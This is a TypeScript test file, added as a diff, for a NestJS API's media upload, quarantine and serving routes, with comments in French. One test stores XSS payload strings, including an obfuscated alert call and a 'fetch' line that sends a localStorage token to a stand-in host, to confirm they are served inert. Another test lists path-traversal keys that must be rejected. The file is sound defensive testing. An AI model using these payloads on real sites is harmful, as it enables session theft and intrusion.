@@ -1,0 +1,294 @@
+/**
+ * T2-08 — routes HTTP des médias sur le serveur NestJS réel du dépôt (PostgreSQL et Valkey réels) : envoi
+ * présigné → quarantaine → promotion → service (DAT-10, DAT-11, DAT-12). Le dépôt d'objets est en mémoire ici ;
+ * la même chaîne sur Garage réel est dans tests/grappe/objets.test.ts. Droits, limites de débit et cloisonnement
+ * sont ceux des autres routes (Garde) : portées `applications:ecrire` et `applications:lire`.
+ */
+import { randomBytes } from 'node:crypto';
+import { afterAll, beforeAll, describe, expect, it } from 'vitest';
+import { RegistreUsagePg, type RegistreUsage } from '../../apps/api/src/donnees/usage-stockage.js';
+import type { ConfigMedias, DepotQuarantaine, PortesApplication } from '../../apps/api/src/domaine/envoi-presigne.js';
+import { banc, requete, type Banc, type Locataire } from './api-base.js';
+import { creerApplication } from './application-essai.js';
+
+const PNG = (n: number, remplissage = 0): Uint8Array => {
+  const o = new Uint8Array(n).fill(remplissage);
+  o.set([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]);
+  return o;
+};
+const depot = (): DepotQuarantaine & { m: Map<string, Uint8Array> } => {
+  const m = new Map<string, Uint8Array>();
+  return {
+    m,
+    deposer: (c, o) => {
+      m.set(c, o);
+      return Promise.resolve();
+    },
+    lire: (c) => Promise.resolve(m.get(c) ?? null),
+    taille: (c) => Promise.resolve(m.get(c)?.length ?? null),
+    supprimer: (c) => {
+      m.delete(c);
+      return Promise.resolve();
+    },
+  };
+};
+
+let b: Banc;
+let registre: RegistreUsagePg;
+const depots = new Map<string, { quarantaine: ReturnType<typeof depot>; servi: ReturnType<typeof depot> }>();
+const depotsDe = (application: string) => {
+  let d = depots.get(application);
+  if (d === undefined) {
+    d = { quarantaine: depot(), servi: depot() };
+    depots.set(application, d);
+  }
+  return d;
+};
+
+/** Le registre n'existe qu'une fois le banc monté : la configuration le désigne par délégation. */
+const delegue: RegistreUsage = {
+  reserver: (...a) => registre.reserver(...a),
+  lire: (r) => registre.lire(r),
+  lireConfirmee: (...a) => registre.lireConfirmee(...a),
+  confirmer: (...a) => registre.confirmer(...a),
+  liberer: (...a) => registre.liberer(...a),
+  purgerExpirees: (...a) => registre.purgerExpirees(...a),
+};
+const medias: ConfigMedias = {
+  registre: delegue,
+  portes: ({ application }): PortesApplication => ({
+    acces: {
+      base: 'http://127.0.0.1:1',
+      region: 'souverain',
+      compartimentQuarantaine: `q-${application}`,
+      cleQuarantaine: { id: 'GK1', secret: 's'.repeat(64) },
+    },
+    ...depotsDe(application),
+  }),
+  analyseur: { analyser: () => Promise.resolve({ etat: 'sain' }) },
+  plafonds: { application: 100_000, locataire: 100_000 },
+  fichierOctets: 50_000,
+  purgeMs: 100,
+};
+
+beforeAll(async () => {
+  b = await banc({ config: { medias } });
+  registre = new RegistreUsagePg(b.pool);
+}, 180_000);
+afterAll(async () => {
+  await b.fermer();
+});
+
+const usage = async (organisationId: string): Promise<number> =>
+  Number(
+    (
+      await b.proprietaire.query<{ octets: string }>('SELECT octets FROM usage_locataire WHERE organisation_id = $1', [
+        organisationId,
+      ])
+    ).rows[0]?.octets ?? 0,
+  );
+
+const envoyer = async (
+  l: Locataire,
+  appId: string,
+  o: { cle: string; type: string; taille: number; fractionne?: boolean },
+) => requete(b.serveur, 'POST', `/api/v1/applications/${appId}/media/uploads`, { jeton: l.jeton, corps: o });
+
+const lireBrut = async (jeton: string, url: string) => {
+  const r = await b.serveur.app
+    .getHttpAdapter()
+    .getInstance()
+    .inject({ method: 'GET', url, headers: { authorization: `Bearer ${jeton}` } });
+  return { statut: r.statusCode, entetes: r.headers, corps: r.rawPayload };
+};
+
+describe('DAT-10, DAT-11, DAT-12 — routes HTTP des médias (serveur réel)', () => {
+  it('DAT-11 : envoi présigné → dépôt en quarantaine → promotion → service ; en-têtes attachment, nosniff, sandbox ; l’affichage intégré est réservé aux images de la liste blanche', async () => {
+    const l = await b.locataire();
+    const a = await creerApplication(b, l);
+    const e = await envoyer(l, a.id, { cle: 'media/photo.png', type: 'image/png', taille: 1000 });
+    expect(e.statut, JSON.stringify(e.corps)).toBe(201);
+    const url = new URL(String(e.corps['url']));
+    expect(url.pathname).toBe(`/q-${a.technique}/q/${String(e.corps['reservation'])}`);
+    expect(url.searchParams.get('X-Amz-SignedHeaders')).toBe('content-length;content-type;host');
+    // Le client dépose directement sur le stockage (ici : la quarantaine en mémoire).
+    const d = depotsDe(a.technique);
+    d.quarantaine.m.set(`q/${String(e.corps['reservation'])}`, PNG(1000, 5));
+    expect(await lireBrut(l.jeton, `/api/v1/applications/${a.id}/media?cle=media/photo.png`)).toMatchObject({
+      statut: 404,
+    });
+    const p = await requete(
+      b.serveur,
+      'POST',
+      `/api/v1/applications/${a.id}/media/uploads/${String(e.corps['reservation'])}/actions/promouvoir`,
+      { jeton: l.jeton },
+    );
+    expect(p.statut, JSON.stringify(p.corps)).toBe(200);
+    expect(p.corps).toEqual({ type: 'image/png', chiffre: false });
+    const r = await lireBrut(l.jeton, `/api/v1/applications/${a.id}/media?cle=media/photo.png`);
+    expect(r.statut).toBe(200);
+    expect(r.entetes['content-disposition']).toMatch(/^attachment; filename="photo\.png"/);
+    expect(r.entetes['x-content-type-options']).toBe('nosniff');
+    expect(r.entetes['content-security-policy']).toBe("default-src 'none'; sandbox");
+    expect(r.entetes['content-type']).toBe('image/png');
+    expect(r.corps.length).toBe(1000);
+    const integre = await lireBrut(l.jeton, `/api/v1/applications/${a.id}/media?cle=media/photo.png&affichage=integre`);
+    expect(integre.entetes['content-disposition']).toMatch(/^inline;/);
+    expect(integre.entetes['x-content-type-options']).toBe('nosniff');
+    // Promotion rejouée, avec un dépôt rejoué en quarantaine : même résultat, objet servi et quota intacts.
+    d.quarantaine.m.set(`q/${String(e.corps['reservation'])}`, PNG(1000, 9));
+    const rejeu = await requete(
+      b.serveur,
+      'POST',
+      `/api/v1/applications/${a.id}/media/uploads/${String(e.corps['reservation'])}/actions/promouvoir`,
+      { jeton: l.jeton },
+    );
+    expect(rejeu.corps).toEqual({ type: 'image/png', chiffre: false });
+    expect(d.servi.m.get('media/photo.png')?.[9]).toBe(5);
+    expect(d.quarantaine.m.size).toBe(0);
+    expect(await usage(l.organisationId)).toBe(1000);
+  });
+
+  it('DAT-11 : textes qui contournent l’heuristique (alert(1), self["ale"+"rt"](1), location=…) : acceptés comme texte, servis INERTES, jamais inline même demandé', async () => {
+    const l = await b.locataire();
+    const a = await creerApplication(b, l);
+    for (const [i, texte] of [
+      'alert(1)',
+      'self["ale"+"rt"](1)',
+      'location="//x.example"',
+      'fetch("//x"+localStorage.t)',
+    ].entries()) {
+      const octets = new TextEncoder().encode(texte);
+      const cle = `notes/n${String(i)}.txt`;
+      const e = await envoyer(l, a.id, { cle, type: 'text/plain', taille: octets.length });
+      expect(e.statut, JSON.stringify(e.corps)).toBe(201);
+      depotsDe(a.technique).quarantaine.m.set(`q/${String(e.corps['reservation'])}`, octets);
+      const p = await requete(
+        b.serveur,
+        'POST',
+        `/api/v1/applications/${a.id}/media/uploads/${String(e.corps['reservation'])}/actions/promouvoir`,
+        { jeton: l.jeton },
+      );
+      expect(p.statut, JSON.stringify(p.corps)).toBe(200);
+      const r = await lireBrut(l.jeton, `/api/v1/applications/${a.id}/media?cle=${cle}&affichage=integre`);
+      expect(r.statut).toBe(200);
+      expect(['text/plain; charset=utf-8', 'application/octet-stream']).toContain(r.entetes['content-type']);
+      expect(r.entetes['content-disposition'], texte).toMatch(/^attachment;/);
+      expect(r.entetes['x-content-type-options']).toBe('nosniff');
+      expect(r.entetes['content-security-policy']).toContain('sandbox');
+    }
+  });
+
+  it('DAT-11 : une promotion ne peut pas viser une autre clé — la réservation fixe la clé servie', async () => {
+    const l = await b.locataire();
+    const a = await creerApplication(b, l);
+    const d = depotsDe(a.technique);
+    d.servi.m.set('media/victime.png', PNG(500, 7));
+    const e = await envoyer(l, a.id, { cle: 'media/mien.png', type: 'image/png', taille: 1000 });
+    d.quarantaine.m.set(`q/${String(e.corps['reservation'])}`, PNG(1000, 3));
+    // La route n'accepte aucun champ de destination : un corps qui en porte un est refusé ou ignoré.
+    const p = await requete(
+      b.serveur,
+      'POST',
+      `/api/v1/applications/${a.id}/media/uploads/${String(e.corps['reservation'])}/actions/promouvoir`,
+      { jeton: l.jeton, corps: { cle: 'media/victime.png' } },
+    );
+    expect(p.statut).toBe(200);
+    expect(d.servi.m.get('media/victime.png')?.[9], 'la victime a été écrasée').toBe(7);
+    expect(d.servi.m.get('media/mien.png')?.[9]).toBe(3);
+  });
+
+  it('DAT-12 : droits et cloisonnement — sans jeton 401, sans portée 403, autre organisation ou autre application 404, clé invalide 422', async () => {
+    const l = await b.locataire();
+    const autre = await b.locataire();
+    const a = await creerApplication(b, l);
+    const autreApp = await creerApplication(b, l);
+    expect((await requete(b.serveur, 'POST', `/api/v1/applications/${a.id}/media/uploads`, { corps: {} })).statut).toBe(
+      401,
+    );
+    const lecteur = await b.jetonDe(l, ['organisations:lire']);
+    const sansDroit = await requete(b.serveur, 'POST', `/api/v1/applications/${a.id}/media/uploads`, {
+      jeton: lecteur,
+      corps: { cle: 'x.png', type: 'image/png', taille: 10 },
+    });
+    expect(sansDroit.statut).toBe(403);
+    expect((await lireBrut(lecteur, `/api/v1/applications/${a.id}/media?cle=x.png`)).statut).toBe(403);
+    // Une autre organisation ne voit pas l'application.
+    expect((await envoyer(autre, a.id, { cle: 'x.png', type: 'image/png', taille: 10 })).statut).toBe(404);
+    // Réservation d'une application promue par une autre application de la même organisation : introuvable.
+    const e = await envoyer(l, a.id, { cle: 'x.png', type: 'image/png', taille: 10 });
+    const croise = await requete(
+      b.serveur,
+      'POST',
+      `/api/v1/applications/${autreApp.id}/media/uploads/${String(e.corps['reservation'])}/actions/promouvoir`,
+      { jeton: l.jeton },
+    );
+    expect(croise.statut).toBe(404);
+    for (const cle of ['../x.png', '/x.png', 'a//b', 'a/./b', 'a b'])
+      expect((await envoyer(l, a.id, { cle, type: 'image/png', taille: 10 })).statut, cle).toBe(422);
+    expect((await envoyer(l, a.id, { cle: 'x.png', type: 'text/html', taille: 10 })).statut).toBe(422);
+    expect((await envoyer(l, a.id, { cle: 'x.png', type: 'image/png', taille: 60_000 })).statut).toBe(413);
+    expect((await envoyer(l, a.id, { cle: 'x.png', type: 'image/png', taille: 0 })).statut).toBe(400);
+  });
+
+  it('DAT-12 : un envoi fractionné signe seulement les parties de la réservation, à la taille imposée', async () => {
+    const l = await b.locataire();
+    const a = await creerApplication(b, l);
+    const e = await envoyer(l, a.id, { cle: 'media/p.png', type: 'image/png', taille: 100, fractionne: true });
+    expect(e.statut, JSON.stringify(e.corps)).toBe(201);
+    expect(e.corps['fractionne']).toMatchObject({ taillePartie: 5 * 1024 * 1024, nombreParties: 1 });
+    const route = `/api/v1/applications/${a.id}/media/uploads/${String(e.corps['reservation'])}/parts`;
+    for (const corps of [
+      { identifiant: 'ID', numero: 10000, taille: 5 * 1024 ** 3 },
+      { identifiant: 'ID', numero: 2, taille: 100 },
+      { identifiant: 'ID', numero: 1, taille: 6 * 1024 * 1024 },
+      { identifiant: 'ID', numero: 1, taille: 101 },
+    ]) {
+      const r = await requete(b.serveur, 'POST', route, { jeton: l.jeton, corps });
+      expect(r.statut, JSON.stringify(corps)).toBe(422);
+    }
+    const ok = await requete(b.serveur, 'POST', route, {
+      jeton: l.jeton,
+      corps: { identifiant: 'ID', numero: 1, taille: 100 },
+    });
+    expect(ok.statut, JSON.stringify(ok.corps)).toBe(200);
+    expect(new URL(String(ok.corps['url'])).searchParams.get('partNumber')).toBe('1');
+  });
+
+  it('DAT-12 : quota du locataire appliqué sur la route (507) ; réservation abandonnée purgée par le tour périodique du serveur', async () => {
+    const l = await b.locataire();
+    const a = await creerApplication(b, l);
+    const pleins = await envoyer(l, a.id, { cle: 'media/a.png', type: 'image/png', taille: 40_000 });
+    expect(pleins.statut).toBe(201);
+    const pleins2 = await envoyer(l, a.id, { cle: 'media/b.png', type: 'image/png', taille: 40_000 });
+    expect(pleins2.statut).toBe(201);
+    expect((await envoyer(l, a.id, { cle: 'media/c.png', type: 'image/png', taille: 40_000 })).statut).toBe(507);
+    expect(await usage(l.organisationId)).toBe(80_000);
+    // Échéance d'une heure par défaut : on force l'échéance en base (horloge de la base) puis le tour du serveur purge.
+    await b.proprietaire.query(
+      "UPDATE reservations_stockage SET echeance = now() - interval '1 minute' WHERE organisation_id = $1",
+      [l.organisationId],
+    );
+    for (let i = 0; i < 50 && (await usage(l.organisationId)) > 0; i++) await new Promise((ok) => setTimeout(ok, 100));
+    expect(await usage(l.organisationId), 'le tour de purge du serveur n’a rien libéré').toBe(0);
+  });
+
+  it('DAT-11 : sans configuration du stockage, les routes répondent 503 (échec fermé)', async () => {
+    const sans = await banc();
+    try {
+      const l = await sans.locataire();
+      const r = await requete(
+        sans.serveur,
+        'POST',
+        `/api/v1/applications/${randomBytes(1).toString('hex')}/media/uploads`,
+        {
+          jeton: l.jeton,
+          corps: { cle: 'x.png', type: 'image/png', taille: 1 },
+        },
+      );
+      expect(r.statut).toBe(503);
+    } finally {
+      await sans.fermer();
+    }
+  });
+});
